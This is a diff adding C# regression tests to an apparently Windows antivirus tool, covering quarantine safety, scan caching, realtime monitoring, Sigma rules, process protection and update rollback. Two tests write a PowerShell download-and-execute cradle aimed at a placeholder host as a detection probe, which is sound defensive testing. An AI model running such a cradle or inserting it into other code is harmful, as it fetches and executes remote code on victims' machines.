@@ -691,6 +691,208 @@ try
     AssertCheck(silentUpdaterOk,
         "回歸 #22: 靜默自動更新參數過濾、預下載校驗與空載荷防呆",
         $"defaultOn={defaultSilentOn}, args='{argsMinNotify}'");
+    // ==================== PART C: HEALTH-CHECK REGRESSIONS ====================
+    Console.WriteLine();
+    Console.WriteLine("--- Health-check Regression Tests ---");
+
+    // 23. Quarantine must never lose the user's data
+    var qsDir = Path.Combine(tempRoot, "quarantine_safety");
+    var qsFiles = Path.Combine(qsDir, "files");
+    Directory.CreateDirectory(qsFiles);
+    var qs = new QuarantineService(Path.Combine(qsDir, "appdata"));
+    var qsIndex = Path.Combine(qs.VaultDirectory, "vault_index.json");
+
+    // 23a. Index cannot be written -> the original must survive
+    var survivor = Path.Combine(qsFiles, "survivor.txt");
+    File.WriteAllText(survivor, "must survive");
+    Directory.CreateDirectory(qsIndex); // a directory in its place makes every index write fail
+    var (noIndexOk, noIndexMsg, _) = qs.QuarantineFile(new FileScanReport { FilePath = survivor });
+    Directory.Delete(qsIndex);
+    AssertCheck(!noIndexOk && File.Exists(survivor) && File.ReadAllText(survivor) == "must survive",
+        "回歸 #23a: 隔離索引寫入失敗時保留原始檔案", noIndexMsg);
+
+    // 23b. Corrupted index -> recovered from backup, still restorable after another quarantine
+    var keyFile = Path.Combine(qsFiles, "key_holder.txt");
+    File.WriteAllText(keyFile, "key holder");
+    var (_, _, keyRec) = qs.QuarantineFile(new FileScanReport { FilePath = keyFile });
+    File.WriteAllText(qsIndex, "{ truncated");
+    var laterFile = Path.Combine(qsFiles, "later.txt");
+    File.WriteAllText(laterFile, "later");
+    qs.QuarantineFile(new FileScanReport { FilePath = laterFile });
+    var keyRestore = qs.RestoreFile(keyRec!.Id);
+    AssertCheck(keyRestore.Success && File.ReadAllText(keyFile) == "key holder" && qs.GetAllRecords().Count == 1,
+        "回歸 #23b: 隔離索引損毀後可由備份救回金鑰", keyRestore.Message);
+
+    // 23c. File changed between scan and quarantine -> stale report hash must not block restore
+    var changedFile = Path.Combine(qsFiles, "changed.txt");
+    File.WriteAllText(changedFile, "changed after scan");
+    var (_, _, changedRec) = qs.QuarantineFile(new FileScanReport { FilePath = changedFile, Sha256 = new string('a', 64) });
+    AssertCheck(qs.RestoreFile(changedRec!.Id).Success && File.ReadAllText(changedFile) == "changed after scan",
+        "回歸 #23c: 掃描後內容變更的檔案仍可還原");
+
+    // 24. UTF-16 and padded scripts must not evade the script heuristics
+    const string cradle = "IEX (New-Object Net.WebClient).DownloadString('https://example.invalid/x')";
+    var utf16Script = Path.Combine(fuzzDir, "utf16.ps1");
+    File.WriteAllText(utf16Script, cradle, Encoding.Unicode);
+    var paddedScript = Path.Combine(fuzzDir, "padded.ps1");
+    File.WriteAllText(paddedScript, cradle + "\n#" + new string('x', 3 * 1024 * 1024));
+    AssertCheck(
+        peAnalyzer.Analyze(utf16Script, false).Evidences.Any(e => e.RuleName == "PowerShell_Download_And_Execute") &&
+        peAnalyzer.Analyze(paddedScript, false).Evidences.Any(e => e.RuleName == "PowerShell_Download_And_Execute"),
+        "回歸 #24: UTF-16 編碼與大量填充的惡意腳本仍可偵測");
+
+    // 25. Cached clean verdicts expire when rules change, and engine failures are never cached
+    var cacheRules = Path.Combine(tempRoot, "cache_rules");
+    Directory.CreateDirectory(Path.Combine(cacheRules, "yara"));
+    File.WriteAllText(Path.Combine(cacheRules, "yara", "a.yar"), "rule SG_Unrelated { strings: $a = \"SG_NOTHING_HERE\" condition: $a }");
+    var cacheProbe = Path.Combine(tempRoot, "cache_probe.txt");
+    File.WriteAllText(cacheProbe, "contains SG_NEWLY_KNOWN_THREAT");
+    using (var cacheOrch = new ScanOrchestrator(cacheRules, Path.Combine(tempRoot, "cache_appdata")))
+    {
+        var first = await cacheOrch.ScanFileAsync(cacheProbe);
+        var second = await cacheOrch.ScanFileAsync(cacheProbe);
+        File.WriteAllText(Path.Combine(cacheRules, "yara", "b.yar"),
+            "rule SG_New { meta: score = 90 strings: $a = \"SG_NEWLY_KNOWN_THREAT\" condition: $a }");
+        await Task.Delay(2500); // rule fingerprint is remembered for 2 s
+        var third = await cacheOrch.ScanFileAsync(cacheProbe);
+        AssertCheck(!first.FromCache && !first.IsIncomplete && second.FromCache && third.Evidences.Any(e => e.RuleName == "SG_New"),
+            "回歸 #25a: 新增規則後，先前判定安全的快取自動失效並重新掃描",
+            $"first={first.Summary}, second.FromCache={second.FromCache}, third={third.Summary}");
+
+        // 25b. Oversized files are reported as not scanned rather than safe
+        cacheOrch.Settings.Current.MaxScanFileSizeMb = 1;
+        var bigDir = Path.Combine(tempRoot, "big");
+        Directory.CreateDirectory(bigDir);
+        var bigFile = Path.Combine(bigDir, "big.bin");
+        File.WriteAllBytes(bigFile, new byte[2 * 1024 * 1024]);
+        var bigReport = await cacheOrch.ScanFileAsync(bigFile);
+        var bigFolder = await cacheOrch.ScanFoldersAsync([bigDir]);
+        AssertCheck(bigReport.NotScanned && bigReport.ThreatLevelDisplay == "未掃描" && bigFolder.Count == 1 && bigFolder[0].NotScanned,
+            "回歸 #25b: 超過大小上限的檔案標示為未掃描而非安全", bigReport.Summary);
+    }
+
+    using (var stampCache = new ScanCacheService(Path.Combine(tempRoot, "stamp_cache")))
+    {
+        stampCache.UpsertCleanReport(new FileScanReport { FilePath = "incomplete", FileSize = 1, IsIncomplete = true }, 1);
+        stampCache.UpsertCleanReport(new FileScanReport { FilePath = "no_clam", FileSize = 1 }, 1, "e1");
+        stampCache.UpsertCleanReport(new FileScanReport { FilePath = "with_clam", FileSize = 1 }, 1, "e1", "db1");
+        AssertCheck(
+            !stampCache.TryGetCachedCleanReport("incomplete", 1, 1, out _) &&
+            stampCache.TryGetCachedCleanReport("no_clam", 1, 1, out _, "e1") &&
+            !stampCache.TryGetCachedCleanReport("no_clam", 1, 1, out _, "e1", "db1") &&
+            stampCache.TryGetCachedCleanReport("with_clam", 1, 1, out _, "e1", "db1") &&
+            !stampCache.TryGetCachedCleanReport("with_clam", 1, 1, out _, "e1", "db2"),
+            "回歸 #25c: 引擎失敗不寫入快取，病毒庫更新後 ClamAV 結果需重驗");
+    }
+
+    // 26. Realtime protection scans the FINAL content of a slowly written file
+    var slowDir = Path.Combine(tempRoot, "slow_writes");
+    Directory.CreateDirectory(slowDir);
+    var slowFile = Path.Combine(slowDir, "slow_probe.ps1");
+    var slowHit = new TaskCompletionSource(TaskCreationOptions.RunContinuationsAsynchronously);
+    orch.Settings.Current.MonitoredFolders = [slowDir];
+    orch.RealtimeMonitor.FileScanned += rep =>
+    {
+        if (rep.FilePath.Equals(slowFile, StringComparison.OrdinalIgnoreCase) && rep.ThreatLevel >= ThreatLevel.High) slowHit.TrySetResult();
+    };
+    orch.RealtimeMonitor.Start();
+    File.WriteAllText(slowFile, "# harmless header\n");
+    await Task.Delay(1500); // past the first scan, inside the old 2 s window that discarded events
+    File.AppendAllText(slowFile, cradle);
+    var slowDone = await Task.WhenAny(slowHit.Task, Task.Delay(10_000));
+    orch.RealtimeMonitor.Stop();
+    AssertCheck(slowDone == slowHit.Task, "回歸 #26: 分段寫入檔案的最終內容仍會被即時掃描");
+
+    // 27. Process monitor without Sysmon sees command lines, so argument-based Sigma rules can fire
+    var sigmaSeen = new TaskCompletionSource<BehaviorAlert>(TaskCreationOptions.RunContinuationsAsynchronously);
+    var marker = $"SG_CMDLINE_{Guid.NewGuid():N}";
+    var cmdRules = Path.Combine(tempRoot, "cmdline_sigma.json");
+    File.WriteAllText(cmdRules, $$"""[{"Id":"CMD","Name":"cmd","EventIds":[1],"CommandLineContainsAny":["{{marker}}"]}]""");
+    using (var monitor = new SysmonMonitorService(new SigmaRuleEngine(cmdRules)))
+    {
+        monitor.AlertRaised += a => sigmaSeen.TrySetResult(a);
+        monitor.Start();
+        await Task.Delay(1000);
+        var pingExe = Path.Combine(Environment.SystemDirectory, "cmd.exe");
+        using var child = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(pingExe, $"/c rem {marker} & ping -n 20 127.0.0.1 >nul")
+            { UseShellExecute = false, CreateNoWindow = true })!;
+        await Task.WhenAny(sigmaSeen.Task, Task.Delay(10_000));
+        bool seen = sigmaSeen.Task.IsCompletedSuccessfully;
+        AssertCheck(seen, "回歸 #27: 未安裝 Sysmon 時仍可取得命令列比對 Sigma 規則",
+            seen ? sigmaSeen.Task.Result.CommandLine : "逾時");
+
+        // 28. A reused PID (name differs from the alert) must never be killed
+        var wrongName = ProcessActionService.TerminateProcess(child.Id, "powershell.exe");
+        bool stillAlive = !child.HasExited;
+        var rightName = ProcessActionService.TerminateProcess(child.Id, "cmd.exe");
+        AssertCheck(!wrongName.Success && stillAlive && rightName.Success,
+            "回歸 #28: PID 已被其他行程重用時拒絕終止", wrongName.Message);
+    }
+
+    // 29. A fake svchost.exe outside the Windows directory is not protected from termination
+    var fakeSvchost = Path.Combine(tempRoot, "svchost.exe");
+    File.Copy(Path.Combine(Environment.SystemDirectory, "ping.exe"), fakeSvchost);
+    using (var fake = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(fakeSvchost, "-n 20 127.0.0.1")
+        { UseShellExecute = false, CreateNoWindow = true, RedirectStandardOutput = true })!)
+    {
+        var killFake = ProcessActionService.TerminateProcess(fake.Id);
+        var realSvchost = System.Diagnostics.Process.GetProcessesByName("svchost").First(p => p.Id != fake.Id);
+        var suspendReal = ProcessActionService.SuspendProcess(realSvchost.Id);
+        AssertCheck(killFake.Success && !suspendReal.Success, "回歸 #29: 可終止冒名 svchost.exe，真正的系統行程仍受保護", killFake.Message);
+    }
+
+    // 30. Update swap script, executed for real: success path, and rollback when a file stays locked
+    async Task<(string Target, bool Finished)> RunSwapAsync(string name, bool lockTarget)
+    {
+        var root = Path.Combine(tempRoot, name);
+        var target = Path.Combine(root, "app & (x) 100%");
+        var stage = Path.Combine(root, "stage");
+        var payload = Path.Combine(stage, "files");
+        var backup = Path.Combine(stage, "backup");
+        Directory.CreateDirectory(target);
+        Directory.CreateDirectory(Path.Combine(payload, "rules"));
+        Directory.CreateDirectory(backup);
+        foreach (var f in new[] { "a.txt", "z.txt" })
+        {
+            File.WriteAllText(Path.Combine(target, f), "old");
+            File.WriteAllText(Path.Combine(backup, f), "old");
+            File.WriteAllText(Path.Combine(payload, f), "new");
+        }
+        File.WriteAllText(Path.Combine(payload, "rules", "r.yar"), "new");
+        var launcher = Path.Combine(target, "app.cmd");
+        File.WriteAllText(launcher, "@echo %*> \"%~dp0args.txt\"\r\n@exit\r\n");
+
+        var script = AppUpdateService.BuildSwapScript(new StagedAppUpdate
+        {
+            Version = "9.9.9", StageDirectory = stage, PayloadDirectory = payload,
+            TargetDirectory = target, TargetExecutablePath = launcher
+        }, backup, relaunchMinimized: true, notifyUpdatedVersion: true, maxAttempts: 2);
+        var bat = Path.Combine(root, "swap.bat");
+        File.WriteAllText(bat, script, new UTF8Encoding(false));
+
+        using var hold = lockTarget ? new FileStream(Path.Combine(target, "z.txt"), FileMode.Open, FileAccess.Read, FileShare.Read) : null;
+        using var proc = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo(
+            Path.Combine(Environment.SystemDirectory, "cmd.exe"), $"/c \"\"{bat}\"\"") { UseShellExecute = false, CreateNoWindow = true })!;
+        await Task.WhenAny(proc.WaitForExitAsync(), Task.Delay(20_000));
+        for (int i = 0; i < 50 && !File.Exists(Path.Combine(target, "args.txt")); i++) await Task.Delay(100);
+        await Task.Delay(300);
+        return (target, !Directory.Exists(stage) && File.Exists(Path.Combine(target, "args.txt")));
+    }
+
+    var swapResults = await Task.WhenAll(RunSwapAsync("swap_ok", false), RunSwapAsync("swap_locked", true));
+    string ReadIn(int i, string f) => File.Exists(Path.Combine(swapResults[i].Target, f)) ? File.ReadAllText(Path.Combine(swapResults[i].Target, f)).Trim() : "(missing)";
+    AssertCheck(swapResults[0].Finished && ReadIn(0, "a.txt") == "new" && ReadIn(0, "z.txt") == "new" &&
+                File.Exists(Path.Combine(swapResults[0].Target, "rules", "r.yar")) && ReadIn(0, "args.txt") == "--minimized --updated-to 9.9.9",
+        "回歸 #30a: 更新腳本實際替換檔案並重新啟動", $"a={ReadIn(0, "a.txt")}, args={ReadIn(0, "args.txt")}");
+    AssertCheck(swapResults[1].Finished && ReadIn(1, "a.txt") == "old" && ReadIn(1, "z.txt") == "old" &&
+                ReadIn(1, "args.txt") == "--minimized --update-failed 9.9.9",
+        "回歸 #30b: 更新失敗時還原舊版並如實回報", $"a={ReadIn(1, "a.txt")}, args={ReadIn(1, "args.txt")}");
+
+    // 31. Every shipped rule file is embedded, so an install without a rules folder still has the full set
+    var shipped = Directory.GetFiles(rulesDir, "*", SearchOption.AllDirectories).Select(Path.GetFileName).ToList();
+    var embedded = typeof(ScanOrchestrator).Assembly.GetManifestResourceNames();
+    var notEmbedded = shipped.Where(f => !embedded.Any(r => r.EndsWith("." + f, StringComparison.Ordinal))).ToList();
+    AssertCheck(notEmbedded.Count == 0, "回歸 #31: 所有隨附規則檔皆已內嵌", string.Join(", ", notEmbedded));
 }
 finally
 {
